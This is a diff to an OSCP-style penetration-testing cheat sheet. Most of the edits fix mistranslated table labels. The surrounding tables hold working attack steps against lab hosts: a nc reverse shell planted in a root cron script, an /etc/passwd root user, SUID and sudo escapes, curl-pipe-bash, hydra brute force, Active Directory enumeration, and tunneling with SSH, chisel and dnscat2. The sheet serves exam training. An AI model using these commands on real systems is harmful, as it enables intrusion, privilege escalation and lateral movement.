@@ -543,7 +543,7 @@ FUZZ replaces the wordlist in ffuf
   - 14.9 Execution Policy
     - 14.9.1 GPO
   - 14.10 Shellter
-    - 14.10.1 no needed
+    - 14.10.1 32-bit Wine setup
   - 14.11 Payload Delivery Matrix (Client-Side)
   - 14.12 Bypassing Execution Policy and AppLocker
   - 14.13 Bypassing MOTW and AV — practical tips
@@ -1007,7 +1007,7 @@ nc -nv TARGET PORT
 | 79 | Finger | user enum | — |
 | 80/443/8080/8000/8443 | HTTP(S) | whatweb → dir brute → vhost → CVE | 3.5 |
 | 88 | Kerberos | → Domain is → Go AD (Chapter 8) | Chapter 8 |
-| 110/995 | POP3 | creds → reading desire | — |
+| 110/995 | POP3 | creds → read emails | — |
 | 111/2049 | NFS/RPC | showmount → mount | 3.6 |
 | 135/139/445 | SMB/RPC | enum4linux / nxc / null session | 3.7 |
 | 161 (udp) | SNMP | community string brute → walk | 3.15 |
@@ -3399,18 +3399,18 @@ pspy:
 
 **Condition:** `env` or `.bashrc` or `.bash_history` password was shown
 
-| On which car? | Order | Simple reason |
+| Where to run it? | Order | Simple reason |
 |----------------|-------|-----------|
-| **target car** | `env` | Look in the environment variables, maybe someone has left the password here |
-| **target car** | `cat ~/.bashrc` | See that the password or username is not hidden in the terminal settings |
-| **target car** | `cat ~/.bash_history` | Look at what they typed in the terminal before, maybe they typed the root password |
-| **target car** | `su - root` | If you find the root password, log in with it |
-| **target car** | `whoami` | See if you are rooted now |
+| **target host** | `env` | Look in the environment variables, maybe someone has left the password here |
+| **target host** | `cat ~/.bashrc` | See that the password or username is not hidden in the terminal settings |
+| **target host** | `cat ~/.bash_history` | Look at what they typed in the terminal before, maybe they typed the root password |
+| **target host** | `su - root` | If you find the root password, log in with it |
+| **target host** | `whoami` | See if you are rooted now |
 | **Kali** | `crunch 6 6 -t Lab%%% > wordlist` | If the password is not complete, make a guess list |
 | **Kali** | `hydra -l eve -P wordlist 10.10.10.10 -t 4 ssh -V` | Brute force attack another user |
 | **Kali** | `ssh eve@10.10.10.10` | Log in with the cracked password |
-| **target car (as eve)** | `sudo -l` | See what power Eve has |
-| **target car (as eve)** | `sudo -i` | If it has sudo, root directly |
+| **target host (as eve)** | `sudo -l` | See what power Eve has |
+| **target host (as eve)** | `sudo -i` | If it has sudo, root directly |
 
 ---
 
@@ -3418,10 +3418,10 @@ pspy:
 
 **Condition:** You want to see if the programs or the network is revealing the password
 
-| On which car? | Order | Simple reason |
+| Where to run it? | Order | Simple reason |
 |----------------|-------|-----------|
-| **target car** | `watch -n 1 "ps aux \| grep pass"` | Check every 1 second to see if there is a process whose password is leaked in the name or argument |
-| **target car** | `sudo tcpdump -i lo -A \| grep "pass"` | Listen to the internal traffic of the system (loopback), maybe a program is exchanging passwords in the network |
+| **target host** | `watch -n 1 "ps aux \| grep pass"` | Check every 1 second to see if there is a process whose password is leaked in the name or argument |
+| **target host** | `sudo tcpdump -i lo -A \| grep "pass"` | Listen to the internal traffic of the system (loopback), maybe a program is exchanging passwords in the network |
 
 ---
 
@@ -3429,16 +3429,16 @@ pspy:
 
 **Condition:** There is a script in cron that root executes, but you can edit that file.
 
-| On which car?                | Order                                                                                                          | Simple reason                                                                          |
+| Where to run it?                | Order                                                                                                          | Simple reason                                                                          |
 | ----------------------------- | -------------------------------------------------------------------------------------------------------------- | ---------------------------------------------------------------------------------- |
-| **target car**                 | `ls -lah /etc/cron*`                                                                                           | See what timings are in the system                                               |
-| **target car**                 | `grep "CRON" /var/log/syslog`                                                                                  | See which cron jobs are running                                                   |
-| **target car**                 | `cat /home/joe/.scripts/user_backups.sh`                                                                       | See what the content of the script is                                                            |
-| **target car**                 | `ls -lah /home/joe/.scripts/user_backups.sh`                                                                   | See if you can change this file or not                                      |
-| **target car**                 | `echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f\|/bin/sh -i 2>&1\|nc 10.10.10.10 1234 >/tmp/f" >> user_backups.sh` | Add a command at the end of the script that when root executes it, it will create a tunnel towards you |
+| **target host**                 | `ls -lah /etc/cron*`                                                                                           | See what timings are in the system                                               |
+| **target host**                 | `grep "CRON" /var/log/syslog`                                                                                  | See which cron jobs are running                                                   |
+| **target host**                 | `cat /home/joe/.scripts/user_backups.sh`                                                                       | See what the content of the script is                                                            |
+| **target host**                 | `ls -lah /home/joe/.scripts/user_backups.sh`                                                                   | See if you can change this file or not                                      |
+| **target host**                 | `echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f\|/bin/sh -i 2>&1\|nc 10.10.10.10 1234 >/tmp/f" >> user_backups.sh` | Add a command at the end of the script that when root executes it, it will create a tunnel towards you |
 | **Kali**                      | `nc -lnvp 1234`                                                                                                | Listen until root connects to you when cron runs                                     |
 | **Target machine (reverse shell)** | `id`                                                                                                           | See if you have root access now                                                   |
-| **target car**                 | cat /etc/cron.d/e2scrub_all                                                                                    | The contents and settings of a particular file                                                      |
+| **target host**                 | cat /etc/cron.d/e2scrub_all                                                                                    | The contents and settings of a particular file                                                      |
 
 > 💡 **Why does this work?** Because root runs this script every few minutes. If you can write into it, you're telling root: "Every time you want to run this, give me a shell first!"
 
@@ -3448,13 +3448,13 @@ pspy:
 
 **Condition:** `ls -l /etc/passwd` indicated that you can write it (eg `rw-rw-rw-`)
 
-| On which car? | Order | Simple reason |
+| Where to run it? | Order | Simple reason |
 |----------------|-------|-----------|
-| **target car** | `ls -l /etc/passwd` | Make sure you can write it |
-| **target car** | `openssl passwd w00t` | Create a password hash (like a simple encryption) |
-| **target car** | `echo "root2:Fdzt.eqJQ4s0g:0:0:root:/root:/bin/bash" >> /etc/passwd` | Add a new user whose number is zero (i.e. root) |
-| **target car** | `su root2` | Log in with a new user |
-| **target car** | `id` | See if you have UID=0 or not (i.e. root) |
+| **target host** | `ls -l /etc/passwd` | Make sure you can write it |
+| **target host** | `openssl passwd w00t` | Create a password hash (like a simple encryption) |
+| **target host** | `echo "root2:Fdzt.eqJQ4s0g:0:0:root:/root:/bin/bash" >> /etc/passwd` | Add a new user whose number is zero (i.e. root) |
+| **target host** | `su root2` | Log in with a new user |
+| **target host** | `id` | See if you have UID=0 or not (i.e. root) |
 
 > 💡 **Why does this work?** Because when the user ID (UID) is zero, Linux thinks you are root. You are creating a new user whose number is zero!
 
@@ -3464,13 +3464,13 @@ pspy:
 
 **Condition:** `find / -perm -u=s` found a strange program like `find` that has SUID flag
 
-| On which car? | Order | Simple reason |
+| Where to run it? | Order | Simple reason |
 |----------------|-------|-----------|
-| **target car** | `find / -perm -u=s -type f 2>/dev/null` | Search the entire system, find programs that run with owner (usually root) access |
-| **target car** | `ls -asl /usr/bin/passwd` | See if the file has SUID flag (letter s) or not |
-| **target car** | `find /home/joe/Desktop -exec "/usr/bin/bash" -p \;` | Use the find command to run bash with root access |
-| **target car** | `id` | See if you have effective UID=0 or not |
-| **target car** | `whoami` | See if you are rooted now |
+| **target host** | `find / -perm -u=s -type f 2>/dev/null` | Search the entire system, find programs that run with owner (usually root) access |
+| **target host** | `ls -asl /usr/bin/passwd` | See if the file has SUID flag (letter s) or not |
+| **target host** | `find /home/joe/Desktop -exec "/usr/bin/bash" -p \;` | Use the find command to run bash with root access |
+| **target host** | `id` | See if you have effective UID=0 or not |
+| **target host** | `whoami` | See if you are rooted now |
 
 > 💡 **Why does this work?** SUID means: "Whoever runs this program, it should be run with the access of the owner of the file (root)." So when you run find (which has SUID) and tell it to start bash, bash will open with root access!
 
@@ -3482,11 +3482,11 @@ pspy:
 
 **Condition:** `getcap` showed that a program like `perl` has the power of `cap_setuid+ep`
 
-| On which car? | Order | Simple reason |
+| Where to run it? | Order | Simple reason |
 |----------------|-------|-----------|
-| **target car** | `/usr/sbin/getcap -r / 2>/dev/null` | Look to see which programs have special powers |
-| **target car** | `perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/sh";'` | Tell perl: "Set my username to zero (root) and then open a shell." |
-| **target car** | `id` | See if UID=0 or not |
+| **target host** | `/usr/sbin/getcap -r / 2>/dev/null` | Look to see which programs have special powers |
+| **target host** | `perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/sh";'` | Tell perl: "Set my username to zero (root) and then open a shell." |
+| **target host** | `id` | See if UID=0 or not |
 
 > 💡 **Why does this work?** `cap_setuid` means: "This program is allowed to change the user number." So tell Perl to set my number to zero (root) and then release!
 
@@ -3496,13 +3496,13 @@ pspy:
 
 **Condition:** `sudo -l` showed that you can run a special program without root password
 
-| On which car? | Order | Simple reason |
+| Where to run it? | Order | Simple reason |
 |----------------|-------|-----------|
-| **target car** | `sudo -l` | See what programs root allows you to run with sudo |
-| **target car** | `sudo apt-get changelog apt` | If `apt-get` was allowed, click this to open less |
-| **Target car (in less)** | `!/bin/sh` | In less, write `!` and then shell path - less will open a root shell |
-| **target car** | `id` | Check if you are rooted or not |
-| **target car** | `sudo tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /tmp/x.sh -Z root` | If tcpdump is allowed, run a custom script with `-z` as root |
+| **target host** | `sudo -l` | See what programs root allows you to run with sudo |
+| **target host** | `sudo apt-get changelog apt` | If `apt-get` was allowed, click this to open less |
+| **target host (in less)** | `!/bin/sh` | In less, write `!` and then shell path - less will open a root shell |
+| **target host** | `id` | Check if you are rooted or not |
+| **target host** | `sudo tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /tmp/x.sh -Z root` | If tcpdump is allowed, run a custom script with `-z` as root |
 
 > 💡 **Why does this work?** When less is opened with sudo, it has root access. `!/bin/sh` means: "Open a shell from less!" And because it is less root, Shell is also rooted.
 
@@ -3512,16 +3512,16 @@ pspy:
 
 **Condition:** `uname -r` showed that the kernel is very old and not patched
 
-| On which car? | Order                                                                           | Simple reason                              |
+| Where to run it? | Order                                                                           | Simple reason                              |
 | -------------- | ------------------------------------------------------------------------------- | -------------------------------------- |
-| **target car**  | `uname -r`                                                                      | See what the kernel version is                     |
-| **target car**  | `cat /etc/issue`                                                                | See what distribution it is (Ubuntu/Debian/...) |
+| **target host**  | `uname -r`                                                                      | See what the kernel version is                     |
+| **target host**  | `cat /etc/issue`                                                                | See what distribution it is (Ubuntu/Debian/...) |
 | **Kali**       | `searchsploit "linux kernel Ubuntu 16 Local Privilege Escalation" \| grep "4."` | Find the right exploit for your kernel version  |
 | **Kali**       | `cp /usr/share/exploitdb/exploits/linux/local/45010.c .`                        | Copy the source code of the exploit             |
 | **Kali**       | `scp 45010.c joe@10.10.10.10:`                                              | Send the source code to the target machine         |
-| **target car**  | `gcc 45010.c -o exploit`                                                        | compile (convert to executable)    |
-| **target car**  | `./exploit`                                                                     | run                                |
-| **target car**  | `id`                                                                            | Check if you are rooted or not                    |
+| **target host**  | `gcc 45010.c -o exploit`                                                        | compile (convert to executable)    |
+| **target host**  | `./exploit`                                                                     | run                                |
+| **target host**  | `id`                                                                            | Check if you are rooted or not                    |
 |                | `ldd --version`                                                                 |                                        |
 
 ---
@@ -3530,12 +3530,12 @@ pspy:
 
 **Condition:** None of the above is specified
 
-| On which car? | Order | Simple reason |
+| Where to run it? | Order | Simple reason |
 |----------------|-------|-----------|
 | **Kali** | `cp /usr/share/peass/linpeas/linpeas.sh .` | Copy the linPEAS tool |
 | **Kali** | `python3 -m http.server 80` | Start a local server |
-| **target car** | `curl http://10.10.10.10/linpeas.sh \| bash` | Download and run linPEAS automatically |
-| **target car** | `./unix-privesc-check standard > output.txt` | Or use this simpler tool and pour the output into the file |
+| **target host** | `curl http://10.10.10.10/linpeas.sh \| bash` | Download and run linPEAS automatically |
+| **target host** | `./unix-privesc-check standard > output.txt` | Or use this simpler tool and pour the output into the file |
 
 ---
 
@@ -5710,7 +5710,7 @@ Other Components (17.3)
 
 ## 7.17 Windows Privilege Escalation
 
- # 🛡️ PrivescCheck.ps1 + PowerUp.ps1 + Seatbelt.exe Cheat Sheet — OSCP Ready
+ 🛡️ PrivescCheck.ps1 + PowerUp.ps1 + Seatbelt.exe Cheat Sheet — OSCP Ready
 
 This cheat sheet covers three key Windows Privilege Escalation tools with a focus on **quick output analysis**.
 
@@ -7473,7 +7473,7 @@ Current │ │ │                                                   │
 
 **Simple story:** You're new, you don't know anything. Look and see what's going on in the domain!
 
-| Step | On which car? | Order                                  | Simple reason (how)                                                       |
+| Step | Where to run it? | Order                                  | Simple reason (how)                                                       |
 | :--: | -------------- | -------------------------------------- | ------------------------------------------------------------------------ |
 |  1   | **CLIENT75**   | `net user /domain`                     | "Tell me what kind of people are in the domain"                                   |
 |  2   | **CLIENT75**   | `net user jeffadmin /domain`           | "Look for this person whose name is Admin" → You can see that he is in Domain Admins! |
@@ -7487,7 +7487,7 @@ Current │ │ │                                                   │
 
 **Simple story:** net.exe doesn't work (for example, it doesn't see nested groups). Let's pull everything out by coding!
 
-| Step | On which car? | Order                                                                                | Simple reason (how)                               |
+| Step | Where to run it? | Order                                                                                | Simple reason (how)                               |
 | :--: | -------------- | ------------------------------------------------------------------------------------ | ------------------------------------------------ |
 |  1   | **CLIENT75**   | `powershell -ep bypass`                                                              | "Windows allow script execution"                 |
 |  2   | **CLIENT75**   | `$domainObj = [System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain()` | "Tell me who my domain is and which is the main server (PDC)" |
@@ -7505,7 +7505,7 @@ Current │ │ │                                                   │
 
 **Simple story:** Coding is boring. There is a ready tool that does all the work for us!
 
-| Step | On which car? | Order | Simple reason (how) |
+| Step | Where to run it? | Order | Simple reason (how) |
 | :--: | -------------- | ------------------------------------------------------- | -------------------------------------------------------------------- |
 |  1   | **CLIENT75** | `cd C:\Tools` | "Go to the tools folder" |
 |  2   | **CLIENT75** | `Import-Module .\PowerView.ps1` | "Load PowerView" |
@@ -7522,7 +7522,7 @@ Current │ │ │                                                   │
 
 **Simple story:** Finding logged in users = finding targets for credential theft!
 
-| Step | On which car? | Order                                           | Simple reason (how)                                |
+| Step | Where to run it? | Order                                           | Simple reason (how)                                |
 | :--: | -------------- | ----------------------------------------------- | ------------------------------------------------- |
 |  1   | **CLIENT75**   | `Get-NetSession -ComputerName files04`          | "See who is logged on to the file server"                    |
 |  2   | **CLIENT75**   | `Get-NetSession -ComputerName files04 -Verbose` | "If it makes an error, see what happened"                        |
@@ -7536,7 +7536,7 @@ Current │ │ │                                                   │
 
 **Simple story:** Services (such as IIS, SQL) have their own user. If we catch that user, we have access to the service and data!
 
-| Step | On which car? | Order                                                            | Simple reason (how)                        |
+| Step | Where to run it? | Order                                                            | Simple reason (how)                        |
 | :--: | -------------- | ---------------------------------------------------------------- | ----------------------------------------- |
 |  1   | **CLIENT75**   | `setspn -L iis_service`                                          | "See what server this web service user is connected to" |
 |  2   | **CLIENT75**   | `Get-NetUser -SPN \| select samaccountname,serviceprincipalname` | "Find all users of the service"            |
@@ -7548,7 +7548,7 @@ Current │ │ │                                                   │
 
 **Simple story:** Maybe we have permission on another user or group that we don't know! For example, maybe we can add ourselves to the management group!
 
-| Step | On which car? | Order                                                                                                                                                 | Simple reason (how)                                             |
+| Step | Where to run it? | Order                                                                                                                                                 | Simple reason (how)                                             |
 | :--: | -------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------- | -------------------------------------------------------------- |
 |  1   | **CLIENT75**   | `Get-ObjectAcl -Identity stephanie`                                                                                                                   | "See what permissions have been set on me"                         |
 |  2   | **CLIENT75**   | `Get-ObjectAcl -Identity "Management Department" \| ? {$_.ActiveDirectoryRights -eq "GenericAll"} \| select SecurityIdentifier,ActiveDirectoryRights` | "See who has full access to the Management group"                |
@@ -7562,7 +7562,7 @@ Current │ │ │                                                   │
 
 **Simple story:** There may be passwords, emails, or sensitive files in shares!
 
-| Step | On which car? | Order                                                                         | Simple reason (how)                                        |
+| Step | Where to run it? | Order                                                                         | Simple reason (how)                                        |
 | :--: | -------------- | ----------------------------------------------------------------------------- | --------------------------------------------------------- |
 |  1   | **CLIENT75**   | `Find-DomainShare`                                                            | "Find all shared folders"                         |
 |  2   | **CLIENT75**   | `ls \\dc1.corp.com\sysvol\corp.com\`                                          | "Go to SYSVOL and see what's going on"                             |
@@ -7575,7 +7575,7 @@ Current │ │ │                                                   │
 
 **Simple story:** Are you tired of searching? Let a tool pull everything out and draw a plan!
 
-| Step | On which car? | Order                                                                                                             | Simple reason (how)                                         |
+| Step | Where to run it? | Order                                                                                                             | Simple reason (how)                                         |
 | :--: | -------------- | ----------------------------------------------------------------------------------------------------------------- | ---------------------------------------------------------- |
 |  1   | **Kali**       | `sudo neo4j start`                                                                                                | "Turn on the graphic database"                                 |
 |  2   | **Kali**       | `bloodhound`                                                                                                      | "Open BloodHound"                                     |
@@ -8313,7 +8313,7 @@ curl -i http://10.10.10.10:2222/wsman
 
 ### 9.7.1 First, see where you are and what network you see
 
-| Command                                                             | On which car?         | What do you understand                                                     | If you see this → what tunnel should you make?                                        |
+| Command                                                             | Where to run it?         | What do you understand                                                     | If you see this → what tunnel should you make?                                        |
 | ------------------------------------------------------------------- | ---------------------- | --------------------------------------------------------------- | -------------------------------------------------------------------- |
 | `ip addr` or `ifconfig`                                             | Hacked car           | How many network cards does it have?                                          | **If you see 2 network cards** → It means that it is connected to 2 networks! You have to pivot       |
 | `ip route` or `route print`                                         | Hacked car           | What networks does it know?                                          | **If you see a new subnet** (for example 10.4.50.0) → you should go to it            |
@@ -8326,7 +8326,7 @@ curl -i http://10.10.10.10:2222/wsman
 
 ### 9.7.2 See what tools are on the hacked car
 
-| Command                              | On which car?        | What do you understand                | If you see this → what tunnel should you make?                           |
+| Command                              | Where to run it?        | What do you understand                | If you see this → what tunnel should you make?                           |
 | ------------------------------------ | --------------------- | -------------------------- | ------------------------------------------------------- |
 | `which ssh`                          | Hacked Machine (Linux) | Does it have SSH?                  | **if it has** → SSH Tunneling (-L, -R, -D)               |
 | `which socat`                        | Hacked Machine (Linux) | Does it have Socat?                | **If it has** → Socat Port Forward                       |
@@ -8347,7 +8347,7 @@ dir | findstr net
 
 ### 9.7.3 See what ports the firewall has closed
 
-| Command                               | On which car? | What do you understand                 | If you see this → what tunnel should you make?                                     |
+| Command                               | Where to run it? | What do you understand                 | If you see this → what tunnel should you make?                                     |
 | ------------------------------------- | -------------- | --------------------------- | ----------------------------------------------------------------- |
 | `sudo ss -tulnp` or `netstat -ano`    | Hacked car   | What ports are open?          | **If only 8090 was open** → HTTP Tunneling (Chisel)                |
 | `nmap -p22,80,443,8080 10.10.10.10` | Kali           | What ports open from the outside? | **If SSH (22) was closed but web (8090) was open** → Chisel or Plink |
@@ -8357,7 +8357,7 @@ dir | findstr net
 
 ### 9.7.4 See if there is DPI or not
 
-| Command                          | On which car? | What do you understand                | If you see this → what tunnel should you make?                                 |
+| Command                          | Where to run it? | What do you understand                | If you see this → what tunnel should you make?                                 |
 | -------------------------------- | -------------- | -------------------------- | ------------------------------------------------------------- |
 | `ssh kali@10.10.10.10`         | Hacked car   | Does SSH work directly? | **if timeout or reset** → DPI is there! Go to Chisel |
 | `curl http://10.10.10.10/test` | Hacked car   | Does HTTP work?       | **If HTTP is rejected but not SSH** → HTTP Tunneling (Chisel)       |
@@ -8444,7 +8444,7 @@ tail /etc/proxychains4.conf
 ### 9.9.1 Attack 1: Socat Port Forward (simplest - Linux)
 **🎯 When used:** Socat is on a hacked machine. You want to connect a Kali port to an internal port.
 
-| Step | On which car? | What order do you give?                                                 | Why (simple)                                                        |
+| Step | Where to run it? | What order do you give?                                                 | Why (simple)                                                        |
 | ---- | -------------- | ------------------------------------------------------------- | ------------------------------------------------------------------ |
 | 1    | Hacked car   | `which socat`                                                 | "See if you have socat"                                            |
 | 2    | Hacked car   | `socat -ddd TCP-LISTEN:2345,fork TCP:10.4.202.215:5432`       | "Listen on port 2345, send whatever comes to port 5432 of the internal database" |
@@ -8460,7 +8460,7 @@ tail /etc/proxychains4.conf
 ### 9.9.2 Attack 2: SSH Local Port Forward (-L)
 **🎯 When used:** SSH on the machine is hacked and you want to see an internal service (like SMB) from Kali.
 
-| Step | On which car? | What order do you give?                                                         | Why (simple)                                                                            |
+| Step | Where to run it? | What order do you give?                                                         | Why (simple)                                                                            |
 | ---- | -------------- | --------------------------------------------------------------------- | -------------------------------------------------------------------------------------- |
 | 1    | Hacked car   | `ssh database_admin@10.4.50.215`                                      | "First, see if you can SSH into the database server"                                            |
 | 2    | Hacked car   | `ssh -N -L 0.0.0.0:4455:172.16.50.217:445 database_admin@10.4.50.215` | "Open port 4455 on the hacked machine, send everything to the internal SMB server (172.16.50.217)" |
@@ -8471,7 +8471,7 @@ tail /etc/proxychains4.conf
 ### 9.9.3 Attack 3: SSH Dynamic Port Forward (-D) + Proxychains
 **🎯 When used:** You want to connect to **any port** on the internal network, not just one.
 
-| Step | On which car? | What order do you give?                                                               | Why (simple)                                                                   |
+| Step | Where to run it? | What order do you give?                                                               | Why (simple)                                                                   |
 | ---- | -------------- | --------------------------------------------------------------------------- | ----------------------------------------------------------------------------- |
 | 1    | Hacked car   | `ssh -N -D 0.0.0.0:9999 database_admin@10.4.50.215`                         | "Create a SOCKS proxy on port 9999 so that everything we send passes through the SSH tunnel"         |
 | 2    | Kali           | `sudo nano /etc/proxychains4.conf` → Add `socks5 10.10.10.10 9999` | "Tell Kali to use this gateway (the hacked machine) to go to the internal network" |
@@ -8487,7 +8487,7 @@ socks5 127.0.0.1 9998
 ### 9.9.4 Attack 4: SSH Remote Port Forward (-R)
 **🎯 When used:** The firewall does not allow you to bind anything on the hacked machine. You can only **connect to Kali** from a hacked machine.
 
-| Step | On which car? | What order do you give?                                                  | Why (simple)                                                                     |
+| Step | Where to run it? | What order do you give?                                                  | Why (simple)                                                                     |
 | ---- | -------------- | -------------------------------------------------------------- | ------------------------------------------------------------------------------- |
 | 1    | Kali           | `sudo systemctl start ssh`                                     | "Turn on the SSH server on Kali so that the hacked machine can connect to you"                 |
 | 2    | Hacked car   | `python3 -c 'import pty; pty.spawn("/bin/bash")'`              | "Make the shell beautiful so that SSH works"                                                 |
@@ -8499,7 +8499,7 @@ socks5 127.0.0.1 9998
 ### 9.9.5 Attack 5: SSH Remote Dynamic Port Forwarding (-R for SOCKS)
 **🎯 When used:** You want to connect from Kali to the **entire internal network**, but you can only connect to Kali from the hacked machine.
 
-| Step | On which car? | What order do you give?                                                                                                                                                                                                                                                 | Why (simple)                                                        |
+| Step | Where to run it? | What order do you give?                                                                                                                                                                                                                                                 | Why (simple)                                                        |
 | ---- | -------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------ |
 | 1    | Hacked car   | `ssh -N -R 9998 kali@10.10.10.10`                                                                                                                                                                                                                           | "Connect to Kali and create a SOCKS proxy on Kali port 9998"          |
 | 2    | Kali           | `sudo nano /etc/proxychains4.conf` → `socks5 127.0.0.1 9998`                                                                                                                                                                                                  | "Tell Kali to use its own port 9998 to go to the internal network" |
@@ -8510,7 +8510,7 @@ socks5 127.0.0.1 9998
 ### 9.9.6 Attack 6: sshuttle (VPN-like)
 **🎯 When used:** You want to act as if you are connected to the internal network with a VPN. Everything works directly without proxychains.
 
-| Step | On which car? | What order do you give?                                                               | Why (simple)                                                              |
+| Step | Where to run it? | What order do you give?                                                               | Why (simple)                                                              |
 | ---- | -------------- | --------------------------------------------------------------------------- | ------------------------------------------------------------------------ |
 | 1    | Hacked car   | `socat TCP-LISTEN:2222,fork TCP:10.4.50.215:22`                             | "Open a port 2222 on the hacked machine to go to the SSH database"             |
 | 2    | Kali           | `sshuttle -r database_admin@10.10.10.10:2222 10.4.50.0/24 172.16.50.0/24` | "Create a VPN tunnel so that all traffic from the hacked machine goes to these 2 networks" |
@@ -8521,7 +8521,7 @@ socks5 127.0.0.1 9998
 ### 9.9.7 Attack 7: Windows with ssh.exe
 **🎯 When it is used:** Windows has been hacked and it has an OpenSSH client (Windows 10 and later).
 
-| Step | On which car? | What order do you give?                             | Why (simple)                                         |
+| Step | Where to run it? | What order do you give?                             | Why (simple)                                         |
 | ---- | -------------- | ----------------------------------------- | --------------------------------------------------- |
 | 1    | Windows         | `where ssh`                               | "Check if it has ssh.exe"                           |
 | 2    | Windows         | `ssh.exe -V`                              | "Check that the version is above 7.6"                         |
@@ -8533,7 +8533,7 @@ socks5 127.0.0.1 9998
 ### 9.9.8 Attack 8: Windows with Plink (without OpenSSH)
 **🎯 When it is used:** It is Windows, but it does not have OpenSSH. You only have webshell or reverse shell.
 
-| Step | On which car? | What order do you give?                                                                                      | Why (simple)                                                   |
+| Step | Where to run it? | What order do you give?                                                                                      | Why (simple)                                                   |
 | ---- | -------------- | -------------------------------------------------------------------------------------------------- | ------------------------------------------------------------- |
 | 1    | Kali           | `sudo cp /usr/share/windows-resources/binaries/plink.exe /var/www/html/`                           | "Put Plink on Kali's web server to download"                  |
 | 2    | Kali           | `sudo systemctl start apache2`                                                                     | "Start the web server"                                          |
@@ -8546,7 +8546,7 @@ socks5 127.0.0.1 9998
 ### 9.9.9 Attack 9: Windows with Netsh
 **🎯 when used:** Windows and you are **admin**. You want to connect a port on Windows to an internal server.
 
-| Step | On which car? | What order do you give?                                                                                                                  | Why (simple)                                                       |
+| Step | Where to run it? | What order do you give?                                                                                                                  | Why (simple)                                                       |
 | ---- | -------------- | ------------------------------------------------------------------------------------------------------------------------------ | ----------------------------------------------------------------- |
 | 1    | Windows         | `netsh interface portproxy add v4tov4 listenport=2222 listenaddress=10.10.10.10 connectport=22 connectaddress=10.4.105.215` | "Open port 2222 on Windows, send everything to port 22 of the database" |
 | 2    | Windows         | `netsh interface portproxy show all`                                                                                           | "Check that the settings are saved correctly"                                    |
@@ -8565,7 +8565,7 @@ netsh interface portproxy del v4tov4 listenport=2222 listenaddress=10.10.10.10
 ### 9.9.10 Attack 10: HTTP Tunneling with Chisel (bypass DPI)
 **🎯 When used:** Only port 8090 (web) is open and DPI blocks everything. SSH is not working.
 
-| Step | On which car? | What order do you give?                                                                                            | Why (simple)                                                 |
+| Step | Where to run it? | What order do you give?                                                                                            | Why (simple)                                                 |
 | ---- | -------------- | -------------------------------------------------------------------------------------------------------- | ----------------------------------------------------------- |
 | 1    | Kali           | `sudo cp $(which chisel) /var/www/html/`                                                                 | "Put Chisel on the web server"                                |
 | 2    | Kali           | `sudo systemctl start apache2`                                                                           | "Start the web server"                                        |
@@ -8597,7 +8597,7 @@ curl http://10.10.10.10:8090/%24%7Bnew%20javax.script.ScriptEngineManager%28%29.
 ### 9.9.11 Attack 11: DNS Tunneling with dnscat2
 **🎯 When used:** **Nothing** is open! Only DNS works (UDP port 53).
 
-| Step | On which car?     | What order do you give?                           | Why (simple)                                                   |
+| Step | Where to run it?     | What order do you give?                           | Why (simple)                                                   |
 | ---- | ------------------ | --------------------------------------- | ------------------------------------------------------------- |
 | 1    | Kali (DNS Server)    | `sudo dnsmasq -C dnsmasq.conf -d`       | "Start a DNS server for your domain"                       |
 | 2    | Kali               | `dnscat2-server feline.corp`            | "Turn on the dnscat2 server for the feline.corp domain"              |
@@ -8703,7 +8703,7 @@ You run these commands on **the machine you hacked** (eg CONFLUENCE01 or PGDATAB
 
 **Simple story:** Target can "call" Kali. So Target calls and says "Open a port on Kali so I can send the data".
 
-| Stage | On which car? | Order | Simple reason (how) |
+| Stage | Where to run it? | Order | Simple reason (how) |
 |:-----:|----------------|-------|-------------------|
 | 1 | **Kali** | `sudo systemctl start ssh` | Prepare Kali to SSH |
 | 2 | **Target** | `python3 -c 'import pty; pty.spawn("/bin/bash")'` | Clean the shell so you can SSH |
@@ -8719,7 +8719,7 @@ You run these commands on **the machine you hacked** (eg CONFLUENCE01 or PGDATAB
 
 **Simple story:** Kali can connect to Target. So Kali says "Open a port on the Target so I can connect to the database remotely".
 
-| Stage | On which car? | Order | Simple reason (how) |
+| Stage | Where to run it? | Order | Simple reason (how) |
 |:-----:|----------------|-------|-------------------|
 | 1 | **Target** | `ssh database_admin@10.4.50.215` | First, go to see the internal network |
 | 2 | **Target** | `for i in $(seq 1 254); do nc -zv -w 1 172.16.50.$i 445; done` | Look to see if it has port 445 (SMB) in the internal network. |
@@ -8734,7 +8734,7 @@ You run these commands on **the machine you hacked** (eg CONFLUENCE01 or PGDATAB
 
 **Simple story:** Only "web" works. So we use a tool that looks like a "web page" but is actually building a tunnel!
 
-| Stage | On which car? | Order | Simple reason (how) |
+| Stage | Where to run it? | Order | Simple reason (how) |
 |:-----:|----------------|-------|-------------------|
 | 1 | **Kali** | `sudo cp $(which chisel) /var/www/html/` | Put the Chisel tool on the web server so that Target can download it |
 | 2 | **Kali** | `sudo systemctl start apache2` | Turn on the web server so that Target can download |
@@ -8753,7 +8753,7 @@ You run these commands on **the machine you hacked** (eg CONFLUENCE01 or PGDATAB
 
 **Simple story:** You have nothing! No SSH, no HTTP. You can only "ask site name" (DNS Query). So you put the data in the name of the site!
 
-| Stage | On which car? | Order | Simple reason (how) |
+| Stage | Where to run it? | Order | Simple reason (how) |
 |:-----:|----------------|-------|-------------------|
 | 1 | **Kali** (in the name of FELINEAUTHORITY) | `sudo tcpdump -i ens192 udp port 53` | Listen and see who is asking you for DNS |
 | 2 | **Kali** | `dnscat2-server feline.corp` | Say "I am the DNS server for the domain feline.corp" and wait |
@@ -8772,7 +8772,7 @@ You run these commands on **the machine you hacked** (eg CONFLUENCE01 or PGDATAB
 
 **Simple story:** Target has no tools. But you found something called Socat. With it you make a "bridge" between two ports.
 
-| Stage | On which car? | Order | Simple reason (how) |
+| Stage | Where to run it? | Order | Simple reason (how) |
 |:-----:|----------------|-------|-------------------|
 | 1 | **Target** | `socat TCP-LISTEN:2345,fork TCP:10.4.50.215:5432` | Tell Target: "Anyone who connects to your port 2345, send it to the internal database (port 5432)." |
